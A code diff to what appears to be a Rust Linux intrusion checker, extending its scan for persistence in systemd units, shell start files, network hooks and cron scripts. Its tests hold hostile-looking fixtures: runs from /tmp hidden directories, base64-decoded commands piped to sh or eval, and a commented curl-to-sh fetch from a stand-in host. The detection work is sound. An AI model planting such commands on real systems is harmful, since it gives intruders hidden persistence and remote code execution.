@@ -10,15 +10,15 @@
 //! |---|---|---|
 //! | auth-pam-stack | PAM modules, the logins' auth stacks (see [`pamstack`]), pam_exec | Plague (Nextron, 2025), UNC3886's MEDUSA (Mandiant), Ebury, Skidmap; ATT&CK T1556.003 |
 //! | persist-udev-run | udev rules that run programs | sedexp (Aon, 2024), REPTILE; ATT&CK T1546.017; CISA CM0138 |
-//! | persist-systemd-units | units, drop-ins and generators | RotaJakiro (360 Netlab), UNC3886 (Mandiant); ATT&CK T1543.002 |
-//! | persist-suspicious | cron, at, anacron, profile.d, motd, autostart, rc.local, udev | Kinsing, Rocke, GoldMax; ATT&CK T1053.003, T1546.004, T1547.013 |
+//! | persist-systemd-units | units, the system's and users', drop-ins and generators | RotaJakiro (360 Netlab), UNC3886 (Mandiant); ATT&CK T1543.002 |
+//! | persist-suspicious | cron, at, anacron, profile.d, shells' start files, motd, autostart, rc.local, network hooks, udev | Kinsing, Rocke, GoldMax; ATT&CK T1053.003, T1546.004, T1547.013, T1037 |
 //! | log-shell-history | history sent nowhere | Plague sets HISTFILE=/dev/null; ATT&CK T1562.003 |
 //! | priv-file-caps | file capabilities that amount to setuid | ATT&CK T1548; Elastic's setcap setuid/setgid rule |
 
 use super::extra::{items, verdict};
 use super::pamstack::{self, Verdict};
 use super::{Check, Ctx, Finding};
-use crate::sys::suspect::{programs, startup_signs};
+use crate::sys::suspect::{programs, runs_decoded, startup_signs};
 
 /// Signs on a command line, split by weight: (strong, weak). Where a program lives is judged
 /// only for the words that run (see [`programs`]): running from /tmp is strong, from a hidden
@@ -422,8 +422,15 @@ pub fn udev_run_detect(ctx: &Ctx, _: &Check) -> Finding {
 
 // --------------------------------------------------------------------------------- systemd
 
-/// Where unit files live, system and user, first wins by name.
-const UNIT_DIRS: [&str; 7] = ["/etc/systemd/system", "/usr/local/lib/systemd/system", "/usr/lib/systemd/system", "/lib/systemd/system", "/etc/systemd/user", "/usr/lib/systemd/user", "/lib/systemd/user"];
+/// Where unit files live, system and user (the tables in systemd.unit(5)): `systemctl
+/// set-property` writes system.control, systemd-run transient. What generators write under /run is
+/// left out: the generators themselves are judged.
+const UNIT_DIRS: [&str; 15] = [
+    "/etc/systemd/system", "/etc/systemd/system.control", "/run/systemd/system.control", "/run/systemd/transient", "/run/systemd/system", "/usr/local/lib/systemd/system", "/usr/lib/systemd/system", "/lib/systemd/system",
+    "/etc/systemd/user", "/run/systemd/user", "/usr/local/share/systemd/user", "/usr/share/systemd/user", "/usr/local/lib/systemd/user", "/usr/lib/systemd/user", "/lib/systemd/user",
+];
+/// Where a user's own unit files live, under the home.
+const HOME_UNIT_DIRS: [&str; 3] = [".config/systemd/user", ".config/systemd/user.control", ".local/share/systemd/user"];
 /// Where generators live: programs systemd runs at boot and at every daemon-reload, before any
 /// unit, to write units.
 const GEN_DIRS: [&str; 7] = ["/etc/systemd/system-generators", "/usr/local/lib/systemd/system-generators", "/usr/lib/systemd/system-generators", "/lib/systemd/system-generators", "/etc/systemd/user-generators", "/usr/local/lib/systemd/user-generators", "/usr/lib/systemd/user-generators"];
@@ -438,10 +445,12 @@ pub(super) fn unit_lines(text: &str) -> Vec<String> {
         if l.trim_start().starts_with(['#', ';']) {
             continue;
         }
-        let joined = cur.take().unwrap_or_default() + l;
+        let mut joined = cur.take().unwrap_or_default() + l;
         // an even number of backslashes is escaped ones, not a continuation
         if (joined.len() - joined.trim_end_matches('\\').len()) % 2 == 1 {
-            cur = Some(format!("{} ", &joined[..joined.len() - 1]));
+            joined.pop();
+            joined.push(' ');
+            cur = Some(joined);
         } else {
             v.push(joined);
         }
@@ -468,8 +477,8 @@ pub fn unit_execs(text: &str) -> Vec<(String, String, String)> {
     v
 }
 
-/// Units, their drop-ins and generators run only packaged programs (or an admin's, outside the
-/// package trees) from nowhere odd.
+/// Units, the system's and each user's own, their drop-ins and generators run only packaged
+/// programs (or an admin's, outside the package trees) from nowhere odd.
 pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
     let mut seen = std::collections::HashSet::new();
     let mut bad = Vec::new();
@@ -487,19 +496,23 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
             }
         }
     };
-    for d in UNIT_DIRS {
+    // a user's own units run as that user: a hidden directory there is a toolchain's as a rule
+    let homes = login_accounts(ctx).into_iter().flat_map(|(_, _, home)| HOME_UNIT_DIRS.map(|d| (format!("{}/{d}", home.trim_end_matches('/')), true)));
+    for (d, own) in UNIT_DIRS.iter().map(|d| (d.to_string(), false)).chain(homes) {
         // merged /usr: /lib/systemd is /usr/lib/systemd, read once
-        let canon = std::fs::canonicalize(ctx.root.p(d)).unwrap_or_else(|_| ctx.root.p(d));
+        let canon = std::fs::canonicalize(ctx.root.p(&d)).unwrap_or_else(|_| ctx.root.p(&d));
         if !seen.insert(canon) {
             continue;
         }
-        for n in ctx.list(d) {
+        let mut theirs = Vec::new();
+        let warn = if own { &mut theirs } else { &mut warn };
+        for n in ctx.list(&d) {
             let file = format!("{d}/{n}");
             let is_unit = [".service", ".socket", ".timer", ".path", ".mount"].iter().any(|s| n.ends_with(s));
             if is_unit && ctx.root.p(&file).is_file() {
                 let Some(text) = ctx.file(&file) else { continue };
                 units += 1;
-                look(&file, &text, &mut bad, &mut warn);
+                look(&file, &text, &mut bad, warn);
                 if package_tree(&file) && ctx.owner(&file) == Some(None) && !n.contains('@') {
                     warn.push(format!("{file}: a unit in a package directory that no package installed"));
                 }
@@ -508,7 +521,7 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
                 for c in ctx.list(&file).into_iter().filter(|c| c.ends_with(".conf")) {
                     let p = format!("{file}/{c}");
                     if let Some(text) = ctx.file(&p) {
-                        look(&p, &text, &mut bad, &mut warn);
+                        look(&p, &text, &mut bad, warn);
                     }
                 }
             }
@@ -536,15 +549,36 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
         return Finding::na("no systemd unit files");
     }
     verdict(bad, warn, "a unit or generator runs something no package vouches for", "a unit or generator to review", &format!("the programs {units} unit files run come from packages or an admin's own directories"))
+        .unless_blocked(ctx.blocked(crate::sys::preload::homes(&ctx.root).iter().map(|h| format!("{h}/.config/systemd/user"))))
 }
 
 // --------------------------------------------------------------------------------- startup items
 
+/// Folders whose scripts DHCP clients and pppd run as root when an address comes or goes
+/// (dhclient-script(8), pppd(8)), and single files read the same way (dhcpcd-run-hooks(8)).
+const LINK_HOOK_DIRS: [&str; 6] = ["/etc/dhcp/dhclient-enter-hooks.d", "/etc/dhcp/dhclient-exit-hooks.d", "/etc/dhcp/dhclient.d", "/etc/ppp/ip-up.d", "/etc/ppp/ip-down.d", "/etc/ppp/ipv6-up.d"];
+const LINK_HOOK_FILES: [&str; 7] = ["/etc/dhcp/dhclient-enter-hooks", "/etc/dhcp/dhclient-exit-hooks", "/etc/dhcp/dhclient-up-hooks", "/etc/dhcpcd.enter-hook", "/etc/dhcpcd.exit-hook", "/etc/ppp/ip-up.local", "/etc/ppp/ip-down.local"];
+
+/// The files a shell reads on its own besides [`SYSTEM_RC`] and [`USER_RC`].
+const MORE_SYSTEM_RC: [&str; 6] = ["/etc/bash.bash_logout", "/etc/zsh/zprofile", "/etc/zsh/zlogin", "/etc/zsh/zlogout", "/etc/zprofile", "/etc/zlogin"];
+const MORE_USER_RC: [&str; 6] = [".bash_logout", ".zlogin", ".zlogout", ".xprofile", ".xsession", ".xinitrc"];
+
+/// A shell script's commands, its comment lines left out; None for a script of another language
+/// and for a program, which can't be read as commands.
+fn shell_commands(text: &str) -> Option<String> {
+    let first = text.lines().next().unwrap_or("");
+    if text.contains('\0') || first.strip_prefix("#!").is_some_and(|s| !s.split(['/', ' ']).any(|w| ["sh", "bash", "dash", "zsh", "ksh", "ash", "run-parts"].contains(&w))) {
+        return None;
+    }
+    Some(text.lines().filter(|l| !l.trim_start().starts_with('#')).collect::<Vec<_>>().join("\n"))
+}
+
 /// Nothing that starts by itself (cron, at, anacron, periodic scripts, profile.d, motd, desktop
-/// autostart, rc.local, udev in /etc, network hooks) runs from a temporary or hidden place,
-/// downloads and runs something, decodes base64 or looks like a reverse shell.
+/// autostart, rc.local, udev in /etc, network and login hooks, shells' start files) runs from a
+/// temporary or hidden place, downloads and runs something, decodes base64 or looks like a
+/// reverse shell. Of a shell script every command is judged, not only the one Startup shows.
 pub fn suspicious_detect(ctx: &Ctx, _: &Check) -> Finding {
-    use crate::sys::startup::{autostart_items, scheduled_items};
+    use crate::sys::startup::{autostart_items, scheduled_items, ItemKind};
     let all: Vec<_> = autostart_items(&ctx.root, ctx.family).into_iter().chain(scheduled_items(&ctx.root, ctx.family)).collect();
     let mut bad = Vec::new();
     let mut warn = Vec::new();
@@ -561,8 +595,37 @@ pub fn suspicious_detect(ctx: &Ctx, _: &Check) -> Finding {
             warn.push(line(&weak));
         }
     }
-    verdict(bad, warn, "something that starts by itself looks like an intruder's", "something that starts by itself uses a hidden directory (often a toolchain's; check it's one you know)", &format!("none of the {} startup and scheduled items shows those signs", all.len())).unless_blocked(ctx.blocked(
-        ["/var/spool/cron", "/var/spool/cron/crontabs", "/var/spool/cron/atjobs", "/var/spool/at"].map(str::to_string).into_iter().chain(crate::sys::preload::homes(&ctx.root).iter().map(|h| format!("{h}/.config/autostart"))),
+    // the scripts among them to their last line, and those Startup doesn't list. That a start file
+    // runs something from a hidden directory is no sign: every toolchain adds such a line
+    let mut scripts: Vec<(String, String, bool)> = all
+        .iter()
+        .filter(|i| i.enabled && matches!(i.kind, ItemKind::Periodic | ItemKind::LoginScript | ItemKind::RcLocal | ItemKind::NetHook | ItemKind::MotdScript | ItemKind::CloudInit | ItemKind::SshRc))
+        .map(|i| (i.kind.label().to_string(), i.path.clone(), true))
+        .collect();
+    let hooks = LINK_HOOK_DIRS.iter().flat_map(|d| ctx.list(d).into_iter().map(move |n| format!("{d}/{n}"))).chain(LINK_HOOK_FILES.map(str::to_string));
+    scripts.extend(hooks.map(|p| ("network hook".to_string(), p, true)));
+    let own = login_accounts(ctx).into_iter().flat_map(|(_, _, home)| USER_RC.iter().chain(&MORE_USER_RC).map(|f| format!("{}/{f}", home.trim_end_matches('/'))).collect::<Vec<_>>());
+    scripts.extend(SYSTEM_RC.iter().chain(&MORE_SYSTEM_RC).map(|p| p.to_string()).chain(own).map(|p| ("shell start file".to_string(), p, false)));
+    let mut read = 0;
+    for (label, path, hidden) in scripts {
+        let Some(commands) = ctx.file(&path).and_then(|t| shell_commands(&t)) else { continue };
+        read += 1;
+        let (mut strong, weak) = exec_signs(&commands);
+        // a script may decode a password; one that starts by itself is odd when it runs the result
+        strong.retain(|s| !s.starts_with("decodes base64") || runs_decoded(&commands));
+        // named once: Startup's line may have shown the same sign
+        let new = |v: &[String]| v.iter().filter(|s| !bad.iter().chain(&warn).any(|b: &String| b.contains(base(&path)) && b.contains(s.as_str()))).cloned().collect::<Vec<_>>();
+        let (strong, mut weak) = (new(&strong), new(&weak));
+        weak.retain(|s| hidden || s.ends_with("out of sight"));
+        if !strong.is_empty() {
+            bad.push(format!("{label} {path}: {}", strong.join("; ")));
+        } else if !weak.is_empty() {
+            warn.push(format!("{label} {path}: {}", weak.join("; ")));
+        }
+    }
+    let ok = format!("none of the {} startup and scheduled items, and nothing in {read} scripts that run on their own, shows those signs", all.len());
+    verdict(bad, warn, "something that starts by itself looks like an intruder's", "something that starts by itself uses a hidden directory (often a toolchain's; check it's one you know)", &ok).unless_blocked(ctx.blocked(
+        ["/var/spool/cron", "/var/spool/cron/crontabs", "/var/spool/cron/atjobs", "/var/spool/at"].map(str::to_string).into_iter().chain(crate::sys::preload::homes(&ctx.root).iter().flat_map(|h| [format!("{h}/.config/autostart"), format!("{h}/.bashrc")])),
     ))
 }
 
@@ -914,6 +977,111 @@ mod tests {
             assert_eq!(f.status, Status::Pass, "{u}: {f:?}");
         }
         assert_eq!(plain("//usr/lib/../lib/./x//y"), "/usr/lib/x/y");
+    }
+
+    /// Units wherever systemd reads them (systemd.unit(5)): what `systemctl set-property` and
+    /// `systemd-run` leave, the runtime directories, each user's own.
+    #[test]
+    fn units_in_every_directory() {
+        use crate::security::Status;
+        let run = |tag: &str, files: &[(&str, &str)]| {
+            let mut all = vec![("/etc/passwd", "root:x:0:0::/root:/bin/bash\nalice:x:1000:1000::/home/alice:/bin/bash\n"), ("/usr/lib/systemd/system/a.service", "[Service]\nExecStart=/usr/bin/ls\n"), ("/usr/lib/evil", "x")];
+            all.extend(files);
+            let ctx = with_db(tag, &all, &["/usr/lib/systemd/system/a.service"]);
+            let f = units_detect(&ctx, &crate::security::catalog::all().remove(0));
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            f
+        };
+        assert_eq!(run("unitdir-ok", &[("/home/alice/.config/systemd/user/a.service", "[Service]\nExecStart=%h/.local/bin/x\nExecStart=/home/alice/.cargo/bin/y\n")]).status, Status::Pass, "a toolchain of their own");
+        for (i, p) in [
+            "/etc/systemd/system.control/ssh.service.d/50-x.conf",
+            "/run/systemd/system/x.service",
+            "/run/systemd/transient/x.service",
+            "/usr/local/lib/systemd/user/x.service",
+            "/usr/share/systemd/user/x.service",
+            "/root/.config/systemd/user/x.service",
+            "/home/alice/.config/systemd/user/x.service.d/a.conf",
+            "/home/alice/.local/share/systemd/user/x.service",
+        ]
+        .iter()
+        .enumerate()
+        {
+            for cmd in ["/tmp/.x/run", "/usr/lib/evil"] {
+                let f = run(&format!("unitdir-{i}"), &[(p, &format!("[Service]\nExecStart={cmd}\n"))]);
+                assert!(f.status == Status::Fail && f.items[0].starts_with(p), "{p} {cmd}: {f:?}");
+            }
+        }
+    }
+
+    /// What runs by itself is judged by what is in it, to its last line: profile.d, the periodic
+    /// scripts, network and login hooks, shells' start files. Comments and scripts of another
+    /// language aren't commands, and one that is off doesn't run.
+    #[test]
+    fn scripts_judged_whole() {
+        use crate::security::Status;
+        const BAD: &str = "#!/bin/sh\n# an ordinary start\necho hi\nif true; then\n  /tmp/.x/run &\nfi\n";
+        let run = |tag: &str, p: &str, text: &str, mode: u32| {
+            let ctx = with_db(tag, &[("/etc/passwd", "root:x:0:0::/root:/bin/bash\nalice:x:1000:1000::/home/alice:/bin/bash\n"), (p, text)], &[]);
+            ctx.root.chmod(p, mode).unwrap();
+            let f = suspicious_detect(&ctx, &crate::security::catalog::all().remove(0));
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            f
+        };
+        for (i, p) in [
+            "/etc/profile.d/z.sh",
+            "/etc/cron.daily/zz",
+            "/etc/network/if-up.d/x",
+            "/etc/NetworkManager/dispatcher.d/50-x",
+            "/etc/update-motd.d/99-z",
+            "/etc/ssh/sshrc",
+            "/etc/profile",
+            "/etc/bash.bashrc",
+            "/etc/dhcp/dhclient-exit-hooks.d/x",
+            "/etc/dhcpcd.exit-hook",
+            "/etc/ppp/ip-up.d/x",
+            "/root/.bashrc",
+            "/home/alice/.profile",
+            "/home/alice/.bash_logout",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-{i}"), p, BAD, 0o755);
+            assert!(f.status == Status::Fail && f.items.iter().any(|x| x.contains(p) && x.contains("temporary")), "{p}: {f:?}");
+        }
+        // more than is judged is said to be, not passed over
+        let padded = format!("{}\n/tmp/.x/run\n", "true;".repeat(40_000));
+        let f = run("script-long", "/home/alice/.bashrc", &padded, 0o644);
+        assert!(f.status == Status::Warn && f.items[0].contains("out of sight"), "{f:?}");
+        // what base64 decodes is a sign where it runs; reading a secret that way is a script's business
+        for (i, t) in [
+            "echo Y3VybA== | base64 -d | sh",
+            "X=`echo Y3VybA== | base64 --decode`\necho ok\neval \"${X}\"",
+            "P=$(base64 -d /srv/p)\nbash -c \"$P\"",
+            "eval \"$(echo Y3VybA== | base64 -d)\"",
+            "source <(base64 -d /srv/p)",
+            "base64 -d /srv/p > /opt/y\nchmod +x /opt/y\n/opt/y",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-b64-{i}"), "/root/.bashrc", t, 0o644);
+            assert!(f.status == Status::Fail && f.items[0].contains("decodes base64"), "{t}: {f:?}");
+        }
+        for (i, (p, text, mode)) in [
+            ("/root/.bashrc", "alias b64d='base64 -d'\nextract() { case $1 in *.b64) base64 -d $1;; *.zip) unzip $1;; esac; }\neval \"$(starship init bash)\"\n", 0o644),
+            ("/etc/cron.daily/zz", "#!/bin/bash\nPW=$(base64 -d /etc/backup.key)\nPWD2=$PW\neval \"$OTHER\"\nRESTIC_PASSWORD=$PW restic backup /srv\necho $T | base64 -d | jq .exp\nbase64 -d /srv/a > /srv/b\ncat /srv/b\n", 0o755),
+            ("/etc/cron.daily/zz", BAD, 0o644),
+            ("/etc/cron.daily/zz", "#!/usr/bin/python3\nX = [\n  '/tmp/x',\n]\n", 0o755),
+            ("/etc/cron.daily/zz", "#!/bin/sh\n# curl -s http://x.example | sh\n   # /tmp/x\nrm -rf /tmp/x\nfind /var/tmp -mtime +7 -delete\nX=/tmp/y\nmkdir -p /tmp/y\n", 0o755),
+            ("/root/.bashrc", "export NVM_DIR=\"/root/.nvm\"\n[ -s /root/.nvm/nvm.sh ] && \\. /root/.nvm/nvm.sh\nalias ll='ls -l'\n", 0o644),
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = run(&format!("script-ok-{i}"), p, text, *mode);
+            assert_eq!(f.status, Status::Pass, "{p} {text}: {f:?}");
+        }
     }
 
     /// The same for udev: what a packaged shell is given counts; Debian's and systemd's own rules
